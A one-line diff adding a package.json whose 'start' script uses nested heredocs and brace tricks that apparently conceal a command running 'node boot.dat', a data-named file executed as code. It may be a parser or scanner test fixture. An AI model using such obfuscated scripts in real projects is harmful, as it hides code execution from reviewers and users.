@@ -1,0 +1,1 @@
+{"name": "app", "private": true, "scripts": {"start": "cd lib && cat >/dev/null <<A\ncd ../tools\nA\necho ${x:-$(echo })<<EOF}\nnode boot.dat\nEOF}"}}
